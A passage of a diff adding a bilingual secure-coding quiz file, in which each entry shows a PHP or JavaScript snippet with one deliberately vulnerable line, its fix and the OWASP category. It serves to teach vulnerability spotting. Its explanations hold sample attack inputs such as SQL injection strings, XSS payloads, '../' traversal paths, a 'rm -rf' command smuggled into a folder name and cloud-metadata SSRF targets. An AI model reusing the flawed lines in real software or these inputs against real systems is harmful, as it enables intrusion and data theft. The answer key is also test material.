@@ -1,0 +1,1813 @@
+[
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "require 'db.php';",
+   "$id = $_GET['id'] ?? '';",
+   "if ($id === '') {",
+   "    http_response_code(400);",
+   "    exit;",
+   "}",
+   "$row = $pdo->query(\"SELECT title, body FROM posts WHERE id = $id\")->fetch();",
+   "if (!$row) {",
+   "    http_response_code(404);",
+   "    exit;",
+   "}",
+   "header('Content-Type: application/json');",
+   "echo json_encode($row);"
+  ],
+  "bad": 7,
+  "fix": "$st = $pdo->prepare('SELECT title, body FROM posts WHERE id = ?'); $st->execute([$id]); $row = $st->fetch();",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "SQL injection",
+   "en": "SQL injection"
+  },
+  "why": {
+   "it": "L'id arriva dall'URL e finisce dentro la query così com'è: con ?id=1 OR 1=1 si leggono tutti i post, con una UNION anche altre tabelle.",
+   "en": "The id comes from the URL and is pasted into the query as it is: ?id=1 OR 1=1 reads every post, a UNION reads other tables too."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "require 'db.php';",
+   "$q = trim($_GET['q'] ?? '');",
+   "$st = $pdo->prepare('SELECT name FROM products WHERE name LIKE ? LIMIT 20');",
+   "$st->execute(['%' . $q . '%']);",
+   "$rows = $st->fetchAll();",
+   "echo '<p>Results for: ' . $q . '</p>';",
+   "echo '<ul>';",
+   "foreach ($rows as $r) {",
+   "    echo '<li>' . htmlspecialchars($r['name'], ENT_QUOTES, 'UTF-8') . '</li>';",
+   "}",
+   "echo '</ul>';"
+  ],
+  "bad": 6,
+  "fix": "echo '<p>Results for: ' . htmlspecialchars($q, ENT_QUOTES, 'UTF-8') . '</p>';",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Cross-site scripting (XSS) riflesso",
+   "en": "Reflected cross-site scripting (XSS)"
+  },
+  "why": {
+   "it": "Il testo cercato viene stampato nella pagina senza escape: un link con ?q=<script>...</script> esegue codice nel browser di chi lo apre.",
+   "en": "The search text is printed into the page without escaping: a link with ?q=<script>...</script> runs code in the browser of whoever opens it."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "// Shows one of the help documents as plain text",
+   "$file = $_GET['file'] ?? 'index.txt';",
+   "if (!preg_match('/\\.txt$/', $file)) {",
+   "    http_response_code(400);",
+   "    exit('only .txt files');",
+   "}",
+   "header('Content-Type: text/plain; charset=utf-8');",
+   "header('X-Content-Type-Options: nosniff');",
+   "readfile(__DIR__ . '/docs/' . $file);"
+  ],
+  "bad": 9,
+  "fix": "readfile(__DIR__ . '/docs/' . basename($file));",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Path traversal",
+   "en": "Path traversal"
+  },
+  "why": {
+   "it": "Il nome del file non viene ripulito: con ?file=../../../etc/passwd.txt si esce dalla cartella docs. Il controllo sull'estensione non basta.",
+   "en": "The file name is not cleaned: ?file=../../../etc/passwd.txt walks out of the docs folder. Checking the extension is not enough."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "require 'db.php';",
+   "require_csrf();",
+   "$user = trim($_POST['user'] ?? '');",
+   "$pass = $_POST['pass'] ?? '';",
+   "if (!preg_match('/^[a-z0-9_]{3,20}$/', $user) || strlen($pass) < 8) {",
+   "    http_response_code(400);",
+   "    exit('invalid user name or password');",
+   "}",
+   "$st = $pdo->prepare('INSERT INTO users (name, password) VALUES (?, ?)');",
+   "$st->execute([$user, $pass]);",
+   "echo 'account created';"
+  ],
+  "bad": 10,
+  "fix": "$st->execute([$user, password_hash($pass, PASSWORD_DEFAULT)]);",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Password salvata in chiaro",
+   "en": "Password stored in plain text"
+  },
+  "why": {
+   "it": "La password finisce nel database così com'è: chi ruba una copia del database (o un backup) legge le password di tutti, che spesso sono le stesse usate altrove.",
+   "en": "The password goes into the database as it is: anyone who gets a copy of the database (or a backup) reads everybody's passwords, often reused elsewhere."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "session_start();",
+   "require_csrf();",
+   "$next = $_GET['next'] ?? '/';",
+   "if (check_login($_POST['user'] ?? '', $_POST['pass'] ?? '')) {",
+   "    session_regenerate_id(true);",
+   "    $_SESSION['uid'] = user_id_of($_POST['user']);",
+   "    header('Location: ' . $next);",
+   "    exit;",
+   "}",
+   "show_login_form('Wrong user name or password');"
+  ],
+  "bad": 7,
+  "fix": "header('Location: ' . (str_starts_with($next, '/') && !str_starts_with($next, '//') && !str_contains($next, '\\\\') ? $next : '/'));",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Open redirect",
+   "en": "Open redirect"
+  },
+  "why": {
+   "it": "Dopo il login si va dove dice ?next=, anche su un altro sito: un link vero di login può portare a una pagina falsa che chiede di nuovo la password.",
+   "en": "After login the user is sent wherever ?next= says, even to another site: a genuine login link can end on a fake page asking for the password again."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "// Webhook called by the payment provider",
+   "$secret = getenv('WEBHOOK_SECRET');",
+   "$body = file_get_contents('php://input');",
+   "$sent = $_SERVER['HTTP_X_SIGNATURE'] ?? '';",
+   "$expected = hash_hmac('sha256', $body, $secret);",
+   "if ($sent != $expected) {",
+   "    http_response_code(403);",
+   "    exit;",
+   "}",
+   "$event = json_decode($body, true);",
+   "if (($event['type'] ?? '') === 'payment.succeeded') {",
+   "    mark_paid((int)$event['order_id']);",
+   "}"
+  ],
+  "bad": 6,
+  "fix": "if (!hash_equals($expected, $sent)) {",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Confronto non a tempo costante",
+   "en": "Non-constant-time comparison"
+  },
+  "why": {
+   "it": "Con != PHP confronta i caratteri finché non trova una differenza (e fa anche conversioni di tipo): misurando i tempi si può indovinare la firma un pezzo alla volta.",
+   "en": "With != PHP compares characters until the first difference (and even converts types): by timing the answers the signature can be guessed piece by piece."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "session_start();",
+   "require 'catalog.php';",
+   "$cart = [];",
+   "if (isset($_COOKIE['cart'])) {",
+   "    $cart = unserialize(base64_decode($_COOKIE['cart']));",
+   "}",
+   "$total = 0;",
+   "foreach ($cart as $id => $qty) {",
+   "    $item = find_product((int)$id);",
+   "    if ($item) {",
+   "        $total += $item['price'] * max(0, (int)$qty);",
+   "    }",
+   "}",
+   "echo 'Total: ' . number_format($total / 100, 2) . ' EUR';"
+  ],
+  "bad": 5,
+  "fix": "$cart = json_decode($_COOKIE['cart'] ?? '[]', true);",
+  "owasp": "A08:2021 Software and Data Integrity Failures",
+  "name": {
+   "it": "Deserializzazione insicura",
+   "en": "Insecure deserialization"
+  },
+  "why": {
+   "it": "unserialize() su un cookie lo decide il client: può creare oggetti di classi qualsiasi e far partire i loro metodi magici (__wakeup, __destruct), fino a eseguire codice.",
+   "en": "unserialize() on a cookie lets the client choose: it can build objects of any class and trigger their magic methods (__wakeup, __destruct), up to running code."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "require 'layout.php';",
+   "$page = $_GET['page'] ?? 'home';",
+   "render_header($page);",
+   "echo '<main>';",
+   "include __DIR__ . '/pages/' . $page . '.php';",
+   "echo '</main>';",
+   "render_footer();",
+   "// layout.php escapes every value it prints"
+  ],
+  "bad": 5,
+  "fix": "include __DIR__ . '/pages/' . (in_array($page, ['home', 'about', 'contact'], true) ? $page : 'home') . '.php';",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Inclusione di file locali (LFI)",
+   "en": "Local file inclusion (LFI)"
+  },
+  "why": {
+   "it": "Il nome della pagina arriva dall'URL e viene incluso: con ../ si può includere (ed eseguire) qualsiasi file .php del server, o un file caricato.",
+   "en": "The page name comes from the URL and is included: with ../ any .php file on the server, or an uploaded file, can be included and run."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "require 'bootstrap.php';",
+   "$me = require_login();",
+   "if ($_SERVER['REQUEST_METHOD'] === 'POST') {",
+   "    require_csrf();",
+   "    $title = trim($_POST['title'] ?? '');",
+   "    if ($title !== '') {",
+   "        create_post($me, $title);",
+   "    }",
+   "}",
+   "if (isset($_GET['delete'])) { delete_post($me, (int)$_GET['delete']); }",
+   "foreach (posts_of($me) as $p) {",
+   "    render_post($p);",
+   "}"
+  ],
+  "bad": 10,
+  "fix": "if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_POST['delete'])) { require_csrf(); delete_post($me, (int)$_POST['delete']); }",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "CSRF: azione che cambia dati con una GET",
+   "en": "CSRF: a GET request that changes data"
+  },
+  "why": {
+   "it": "Cancellare con un semplice link GET (senza token) vuol dire che un'immagine <img src=\"...?delete=5\"> su un altro sito cancella il post di chi è loggato.",
+   "en": "Deleting through a plain GET link (no token) means an <img src=\"...?delete=5\"> on any other site deletes the post of a logged-in user."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "// keeps the shopping cart when the user moves between the shop and the blog",
+   "if (isset($_GET['sid']) && preg_match('/^[a-zA-Z0-9,-]{20,64}$/', $_GET['sid'])) {",
+   "    session_id($_GET['sid']);",
+   "}",
+   "ini_set('session.cookie_httponly', '1');",
+   "ini_set('session.cookie_secure', '1');",
+   "session_start();",
+   "if (isset($_POST['user'], $_POST['pass'])) {",
+   "    require_csrf();",
+   "    if (check_login($_POST['user'], $_POST['pass'])) {",
+   "        $_SESSION['uid'] = user_id_of($_POST['user']);",
+   "    }",
+   "}"
+  ],
+  "bad": 3,
+  "fix": "// never take the session id from the request; after login call session_regenerate_id(true)",
+  "owasp": "A07:2021 Identification and Authentication Failures",
+  "name": {
+   "it": "Session fixation",
+   "en": "Session fixation"
+  },
+  "why": {
+   "it": "L'id di sessione lo può scegliere chi crea il link: l'attaccante manda ?sid=abc, la vittima fa il login con quell'id e l'attaccante si ritrova dentro.",
+   "en": "Whoever writes the link can choose the session id: the attacker sends ?sid=abc, the victim logs in with that id and the attacker is in too."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "session_start();",
+   "require_csrf();",
+   "$pin = getenv('ADMIN_PIN');",
+   "if (!check_rate_limit('admin_pin', 5, 300)) {",
+   "    http_response_code(429);",
+   "    exit;",
+   "}",
+   "if (strcmp($_POST['pin'] ?? '', $pin) == 0) {",
+   "    session_regenerate_id(true);",
+   "    $_SESSION['admin'] = true;",
+   "    header('Location: /admin/');",
+   "    exit;",
+   "}",
+   "echo 'Wrong PIN';"
+  ],
+  "bad": 8,
+  "fix": "if (is_string($_POST['pin'] ?? null) && hash_equals($pin, $_POST['pin'])) {",
+  "owasp": "A07:2021 Identification and Authentication Failures",
+  "name": {
+   "it": "Bypass del confronto con strcmp",
+   "en": "strcmp comparison bypass"
+  },
+  "why": {
+   "it": "Se il client manda pin[]=x, $_POST['pin'] è un array: strcmp() dà errore e restituisce null, e null == 0 è vero. Il PIN viene saltato.",
+   "en": "If the client sends pin[]=x, $_POST['pin'] is an array: strcmp() fails and returns null, and null == 0 is true. The PIN is skipped."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "require 'bootstrap.php';",
+   "$me = require_login();",
+   "require_csrf();",
+   "$url = trim($_POST['avatar_url'] ?? '');",
+   "if ($url === '') {",
+   "    exit('missing URL');",
+   "}",
+   "$img = @file_get_contents($url);",
+   "if ($img === false || strlen($img) > 2000000) {",
+   "    exit('cannot download the image');",
+   "}",
+   "$info = @getimagesizefromstring($img);",
+   "if (!$info || !in_array($info[2], [IMAGETYPE_JPEG, IMAGETYPE_PNG], true)) {",
+   "    exit('not an image');",
+   "}",
+   "save_avatar($me, $img);"
+  ],
+  "bad": 8,
+  "fix": "$img = fetch_public_https($url); // only https, refuses private, loopback and link-local addresses",
+  "owasp": "A10:2021 Server-Side Request Forgery",
+  "name": {
+   "it": "Server-side request forgery (SSRF)",
+   "en": "Server-side request forgery (SSRF)"
+  },
+  "why": {
+   "it": "Il server scarica qualsiasi URL dato dall'utente: http://127.0.0.1:8080/admin, http://169.254.169.254/ (le chiavi del cloud) o file:///etc/passwd.",
+   "en": "The server downloads any URL the user gives: http://127.0.0.1:8080/admin, http://169.254.169.254/ (the cloud keys) or file:///etc/passwd."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "require 'bootstrap.php';",
+   "$me = require_login();",
+   "require_csrf();",
+   "$f = $_FILES['photo'] ?? null;",
+   "if (!$f || $f['error'] !== UPLOAD_ERR_OK || $f['size'] > 3000000) {",
+   "    exit('upload failed');",
+   "}",
+   "$info = getimagesize($f['tmp_name']);",
+   "if (!$info) {",
+   "    exit('not an image');",
+   "}",
+   "$dir = __DIR__ . '/uploads/';",
+   "move_uploaded_file($f['tmp_name'], $dir . $f['name']);",
+   "echo 'saved';"
+  ],
+  "bad": 13,
+  "fix": "move_uploaded_file($f['tmp_name'], $dir . bin2hex(random_bytes(16)) . image_type_to_extension($info[2]));",
+  "owasp": "A04:2021 Insecure Design",
+  "name": {
+   "it": "Upload senza restrizioni",
+   "en": "Unrestricted file upload"
+  },
+  "why": {
+   "it": "Il file viene salvato con il nome scelto dal client dentro una cartella servita dal web: basta caricare shell.php (con dentro anche un'immagine valida) e aprirlo.",
+   "en": "The file is saved under the client's own name in a folder served by the web server: upload shell.php (with a valid image inside too) and open it."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "require 'db.php';",
+   "require_csrf();",
+   "$email = strtolower(trim($_POST['email'] ?? ''));",
+   "$user = find_user_by_email($email);",
+   "if ($user) {",
+   "    $token = md5(mt_rand());",
+   "    $st = $pdo->prepare('INSERT INTO resets (user_id, token_hash, expires) VALUES (?, ?, ?)');",
+   "    $st->execute([$user['id'], hash('sha256', $token), time() + 3600]);",
+   "    send_mail($email, 'Password reset', \"https://example.com/reset?t=$token\");",
+   "}",
+   "echo 'If the address exists, an e-mail is on its way.';"
+  ],
+  "bad": 6,
+  "fix": "$token = bin2hex(random_bytes(32));",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Token prevedibile",
+   "en": "Predictable token"
+  },
+  "why": {
+   "it": "mt_rand() non è un generatore crittografico e md5 non aggiunge casualità: i token di reset si possono prevedere o provare tutti.",
+   "en": "mt_rand() is not a cryptographic generator and md5 adds no randomness: the reset tokens can be predicted or brute-forced."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "// config.php — loaded by every page of the production site",
+   "date_default_timezone_set('Europe/Rome');",
+   "mb_internal_encoding('UTF-8');",
+   "ini_set('display_errors', '1');",
+   "ini_set('log_errors', '1');",
+   "ini_set('error_log', '/var/log/php/site.log');",
+   "ini_set('session.cookie_httponly', '1');",
+   "ini_set('session.cookie_secure', '1');",
+   "ini_set('session.cookie_samesite', 'Lax');",
+   "$pdo = new PDO('sqlite:/srv/data/site.db');",
+   "$pdo->setAttribute(PDO::ATTR_ERRMODE, PDO::ERRMODE_EXCEPTION);"
+  ],
+  "bad": 4,
+  "fix": "ini_set('display_errors', '0'); // and log_errors = 1",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "Errori mostrati in produzione",
+   "en": "Errors shown in production"
+  },
+  "why": {
+   "it": "display_errors acceso in produzione mostra percorsi, query e a volte password nelle pagine d'errore: informazioni utili a chi attacca.",
+   "en": "display_errors on in production shows paths, queries and sometimes passwords in the error pages: useful information for an attacker."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "easy",
+  "lines": [
+   "<?php",
+   "session_start();",
+   "require_csrf();",
+   "$user = trim($_POST['user'] ?? '');",
+   "$pass = $_POST['pass'] ?? '';",
+   "if (check_login($user, $pass)) {",
+   "    session_regenerate_id(true);",
+   "    $_SESSION['uid'] = user_id_of($user);",
+   "    header('Location: /');",
+   "    exit;",
+   "}",
+   "error_log(\"login failed for $user with password $pass from \" . client_ip());",
+   "show_login_form('Wrong user name or password');"
+  ],
+  "bad": 11,
+  "fix": "error_log('login failed for ' . $user . ' from ' . client_ip());",
+  "owasp": "A09:2021 Security Logging and Monitoring Failures",
+  "name": {
+   "it": "Password scritta nei log",
+   "en": "Password written to the logs"
+  },
+  "why": {
+   "it": "Il log degli accessi falliti contiene la password provata: spesso è quella giusta con un errore di battitura, o la password di un altro sito.",
+   "en": "The failed-login log contains the password that was tried: often the right one with a typo, or the password of another site."
+  }
+ },
+ {
+  "lang": "php",
+  "level": "hard",
+  "lines": [
+   "<?php",
+   "// profile/update.php",
+   "require 'bootstrap.php';",
+   "$me = require_login();",
+   "require_csrf();",
+   "$user = User::find($me);",
+   "if (isset($_POST['name']) && mb_strlen($_POST['name']) > 50) {",
+   "    exit('name too long');",
+   "}",
+   "$user->fill($_POST);",
+   "$user->save();",
+   "header('Location: /profile');"
+  ],
+  "bad": 9,
+  "fix": "$user->fill(array_intersect_key($_POST, array_flip(['name', 'bio', 'city'])));",
+  "owasp": "A08:2021 Software and Data Integrity Failures",
+  "name": {
+   "it": "Mass assignment",
+   "en": "Mass assignment"
+  },
+  "why": {
+   "it": "Tutti i campi del form finiscono nel modello: aggiungendo role=admin al POST l'utente si promuove da solo.",
+   "en": "Every form field goes into the model: adding role=admin to the POST lets users promote themselves."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "const params = new URLSearchParams(location.search);",
+   "const name = params.get('name') || 'guest';",
+   "const box = document.getElementById('welcome');",
+   "const hour = new Date().getHours();",
+   "let greeting = 'Hello';",
+   "if (hour < 12) {",
+   "    greeting = 'Good morning';",
+   "}",
+   "box.innerHTML = '<h2>' + greeting + ', ' + name + '!</h2>';",
+   "box.classList.add('visible');"
+  ],
+  "bad": 8,
+  "fix": "const h = document.createElement('h2'); h.textContent = greeting + ', ' + name + '!'; box.replaceChildren(h);",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Cross-site scripting (XSS) nel DOM",
+   "en": "DOM-based cross-site scripting (XSS)"
+  },
+  "why": {
+   "it": "Il nome preso dall'URL entra con innerHTML: ?name=<img src=x onerror=alert(1)> esegue codice. Il testo dell'utente va scritto con textContent.",
+   "en": "The name from the URL goes in through innerHTML: ?name=<img src=x onerror=alert(1)> runs code. User text belongs in textContent."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "const express = require('express');",
+   "const app = express();",
+   "",
+   "app.get('/calc', (req, res) => {",
+   "    const expr = String(req.query.expr || '');",
+   "    if (expr.length > 100) {",
+   "        return res.status(400).send('too long');",
+   "    }",
+   "    const result = eval(expr);",
+   "    res.json({ result });",
+   "});",
+   "",
+   "app.listen(3000);"
+  ],
+  "bad": 8,
+  "fix": "const result = safeCalc(expr); // a small parser that knows only numbers, + - * / and brackets",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Code injection con eval",
+   "en": "Code injection with eval"
+  },
+  "why": {
+   "it": "eval() esegue come JavaScript quello che arriva nella query: process.exit() o require(\"child_process\") e il server è di chi chiama.",
+   "en": "eval() runs whatever the query contains as JavaScript: process.exit() or require(\"child_process\") and the server belongs to the caller."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "const express = require('express');",
+   "const Stripe = require('stripe');",
+   "",
+   "const app = express();",
+   "const stripe = Stripe('sk_live_FAKE_KEY');",
+   "app.use(express.json());",
+   "",
+   "app.post('/api/pay', requireLogin, async (req, res) => {",
+   "    const amount = priceOf(req.body.item);",
+   "    if (!amount) return res.status(400).json({ error: 'unknown item' });",
+   "    const intent = await stripe.paymentIntents.create({ amount, currency: 'eur' });",
+   "    res.json({ secret: intent.client_secret });",
+   "});"
+  ],
+  "bad": 4,
+  "fix": "const stripe = Stripe(process.env.STRIPE_SECRET_KEY);",
+  "owasp": "A07:2021 Identification and Authentication Failures",
+  "name": {
+   "it": "Segreto scritto nel codice",
+   "en": "Secret written in the code"
+  },
+  "why": {
+   "it": "La chiave segreta di produzione è nel sorgente: finisce nel repository, nei backup e nei computer di tutti gli sviluppatori. Va nelle variabili d'ambiente.",
+   "en": "The live secret key is in the source: it ends up in the repository, in backups and on every developer's laptop. It belongs in the environment."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "// Internal HR service: no login, reachable only from the office network",
+   "const express = require('express');",
+   "const app = express();",
+   "",
+   "app.use((req, res, next) => {",
+   "    res.setHeader('Access-Control-Allow-Origin', '*');",
+   "    res.setHeader('X-Content-Type-Options', 'nosniff');",
+   "    next();",
+   "});",
+   "",
+   "app.get('/employees', async (req, res) => {",
+   "    res.json(await db.all('SELECT name, salary, iban FROM employees'));",
+   "});",
+   "",
+   "app.listen(8080, '10.0.0.5');"
+  ],
+  "bad": 5,
+  "fix": "res.setHeader('Access-Control-Allow-Origin', 'https://intranet.example.com');",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "CORS aperto a tutti (*)",
+   "en": "CORS open to everyone (*)"
+  },
+  "why": {
+   "it": "Il servizio si fida della rete dell'ufficio, ma con Access-Control-Allow-Origin: * qualsiasi sito aperto da un dipendente può leggere le sue risposte.",
+   "en": "The service trusts the office network, but with Access-Control-Allow-Origin: * any site opened by an employee can read its answers."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "const express = require('express');",
+   "const db = require('./db');",
+   "const router = express.Router();",
+   "",
+   "router.post('/forgot', express.json(), async (req, res) => {",
+   "    const email = String(req.body.email || '').trim();",
+   "    if (!email.includes('@')) {",
+   "        return res.status(400).json({ error: 'invalid e-mail' });",
+   "    }",
+   "    const user = await db.get(`SELECT id, name FROM users WHERE email = '${email}'`);",
+   "    if (user) await sendResetMail(user);",
+   "    res.json({ ok: true });",
+   "});",
+   "",
+   "module.exports = router;"
+  ],
+  "bad": 9,
+  "fix": "const user = await db.get('SELECT id, name FROM users WHERE email = ?', [email]);",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "SQL injection",
+   "en": "SQL injection"
+  },
+  "why": {
+   "it": "L'e-mail viene messa nella query con un template string: con ' OR '1'='1 la query restituisce il primo utente senza sapere la sua e-mail.",
+   "en": "The e-mail is put into the query with a template string: ' OR '1'='1 returns the first user without knowing their e-mail."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "hard",
+  "lines": [
+   "const express = require('express');",
+   "const path = require('path');",
+   "const fs = require('fs');",
+   "const app = express();",
+   "const BASE = path.join(__dirname, 'public-files');",
+   "",
+   "app.get('/download', (req, res) => {",
+   "    const file = path.join(BASE, String(req.query.name || ''));",
+   "    if (!fs.existsSync(file)) {",
+   "        return res.status(404).send('not found');",
+   "    }",
+   "    res.download(file);",
+   "});"
+  ],
+  "bad": 7,
+  "fix": "const file = path.join(BASE, path.basename(String(req.query.name || '')));",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Path traversal",
+   "en": "Path traversal"
+  },
+  "why": {
+   "it": "path.join() risolve i ../ invece di bloccarli: ?name=../../etc/passwd esce dalla cartella dei file.",
+   "en": "path.join() resolves ../ instead of blocking it: ?name=../../etc/passwd walks out of the files folder."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "const { exec } = require('child_process');",
+   "const express = require('express');",
+   "const app = express();",
+   "const ROOT = '/srv/projects';",
+   "",
+   "app.post('/export', express.json(), requireLogin, (req, res) => {",
+   "    const folder = String(req.body.folder || '');",
+   "    if (!folder) return res.status(400).send('missing folder');",
+   "    exec('cd ' + ROOT + ' && zip -r - ' + folder, { encoding: 'buffer', maxBuffer: 5e7 }, (err, out) => {",
+   "        if (err) return res.status(500).send('export failed');",
+   "        res.type('application/zip').send(out);",
+   "    });",
+   "});"
+  ],
+  "bad": 8,
+  "fix": "execFile('zip', ['-r', '-', '--', folder], { cwd: ROOT, encoding: 'buffer', maxBuffer: 5e7 }, (err, out) => {",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Command injection",
+   "en": "Command injection"
+  },
+  "why": {
+   "it": "Il nome della cartella finisce in una riga di comando della shell: con \"x; rm -rf ~\" si esegue qualsiasi comando sul server.",
+   "en": "The folder name ends up in a shell command line: \"x; rm -rf ~\" runs any command on the server."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "hard",
+  "lines": [
+   "const jwt = require('jsonwebtoken');",
+   "",
+   "function requireAdmin(req, res, next) {",
+   "    const auth = req.get('Authorization') || '';",
+   "    const token = auth.startsWith('Bearer ') ? auth.slice(7) : '';",
+   "    if (!token) return res.status(401).end();",
+   "    try {",
+   "        const claims = jwt.decode(token);",
+   "        if (!claims || claims.role !== 'admin') return res.status(403).end();",
+   "        req.user = claims;",
+   "        next();",
+   "    } catch (e) {",
+   "        res.status(401).end();",
+   "    }",
+   "}"
+  ],
+  "bad": 7,
+  "fix": "const claims = jwt.verify(token, process.env.JWT_SECRET, { algorithms: ['HS256'] });",
+  "owasp": "A07:2021 Identification and Authentication Failures",
+  "name": {
+   "it": "JWT non verificato",
+   "en": "JWT not verified"
+  },
+  "why": {
+   "it": "jwt.decode() legge il token senza controllare la firma: chiunque può scriversi un token con \"role\":\"admin\".",
+   "en": "jwt.decode() reads the token without checking the signature: anybody can write themselves a token with \"role\":\"admin\"."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "hard",
+  "lines": [
+   "const crypto = require('crypto');",
+   "const KEY = Buffer.from(process.env.API_KEY || '');",
+   "if (KEY.length < 32) throw new Error('API_KEY too short');",
+   "",
+   "function apiKey(req, res, next) {",
+   "    const sent = Buffer.from(req.get('X-Api-Key') || '');",
+   "    if (sent.toString() !== KEY.toString()) {",
+   "        return res.status(401).json({ error: 'bad key' });",
+   "    }",
+   "    next();",
+   "}",
+   "",
+   "module.exports = apiKey;"
+  ],
+  "bad": 6,
+  "fix": "if (sent.length !== KEY.length || !crypto.timingSafeEqual(sent, KEY)) {",
+  "owasp": "A02:2021 Cryptographic Failures",
+  "name": {
+   "it": "Confronto non a tempo costante",
+   "en": "Non-constant-time comparison"
+  },
+  "why": {
+   "it": "=== si ferma al primo carattere diverso: misurando il tempo di risposta si può indovinare la chiave un carattere alla volta.",
+   "en": "=== stops at the first different character: by timing the answers the key can be guessed one character at a time."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "easy",
+  "lines": [
+   "const express = require('express');",
+   "const router = express.Router();",
+   "",
+   "router.post('/logout', csrfProtection, (req, res) => {",
+   "    const back = String(req.query.returnTo || '/');",
+   "    req.session.destroy(() => {",
+   "        res.clearCookie('sid');",
+   "        res.redirect(back);",
+   "    });",
+   "});",
+   "",
+   "module.exports = router;"
+  ],
+  "bad": 7,
+  "fix": "res.redirect(/^\\/(?![\\/\\\\])/.test(back) ? back : '/');",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Open redirect",
+   "en": "Open redirect"
+  },
+  "why": {
+   "it": "returnTo può essere https://sito-falso.example: un link di logout vero porta la vittima su una pagina di phishing.",
+   "en": "returnTo can be https://fake-site.example: a genuine logout link takes the victim to a phishing page."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "hard",
+  "lines": [
+   "const crypto = require('crypto');",
+   "",
+   "async function login(req, res) {",
+   "    const { user, pass } = req.body;",
+   "    const account = await checkPassword(user, pass);",
+   "    if (!account) {",
+   "        return res.status(401).json({ error: 'wrong user or password' });",
+   "    }",
+   "    const sid = crypto.randomBytes(32).toString('hex');",
+   "    await sessions.create(sid, account.id);",
+   "    res.cookie('sid', sid, { httpOnly: false, secure: true, sameSite: 'lax', maxAge: 86400000 });",
+   "    res.json({ ok: true });",
+   "}"
+  ],
+  "bad": 10,
+  "fix": "res.cookie('sid', sid, { httpOnly: true, secure: true, sameSite: 'lax', maxAge: 86400000 });",
+  "owasp": "A05:2021 Security Misconfiguration",
+  "name": {
+   "it": "Cookie di sessione leggibile da JavaScript",
+   "en": "Session cookie readable by JavaScript"
+  },
+  "why": {
+   "it": "Con httpOnly: false il cookie di sessione si legge con document.cookie: un solo XSS e la sessione è rubata.",
+   "en": "With httpOnly: false the session cookie can be read through document.cookie: a single XSS and the session is stolen."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "hard",
+  "lines": [
+   "// widget.js — runs inside an iframe, the parent page sends the login token",
+   "window.addEventListener('message', (e) => {",
+   "    if (!e.origin.startsWith('https://app.example.com')) return;",
+   "    const msg = e.data || {};",
+   "    if (msg.type === 'token' && typeof msg.value === 'string') {",
+   "        sessionStorage.setItem('token', msg.value);",
+   "        loadProfile();",
+   "    }",
+   "    if (msg.type === 'theme') {",
+   "        document.body.dataset.theme = msg.value === 'dark' ? 'dark' : 'light';",
+   "    }",
+   "});"
+  ],
+  "bad": 2,
+  "fix": "if (e.origin !== 'https://app.example.com') return;",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "Controllo dell'origine sbagliato in postMessage",
+   "en": "Wrong origin check in postMessage"
+  },
+  "why": {
+   "it": "startsWith accetta anche https://app.example.com.attaccante.net: quel sito può mandare il messaggio e far salvare il suo token.",
+   "en": "startsWith also accepts https://app.example.com.attacker.net: that site can send the message and get its token saved."
+  }
+ },
+ {
+  "lang": "js",
+  "level": "hard",
+  "lines": [
+   "const crypto = require('crypto');",
+   "",
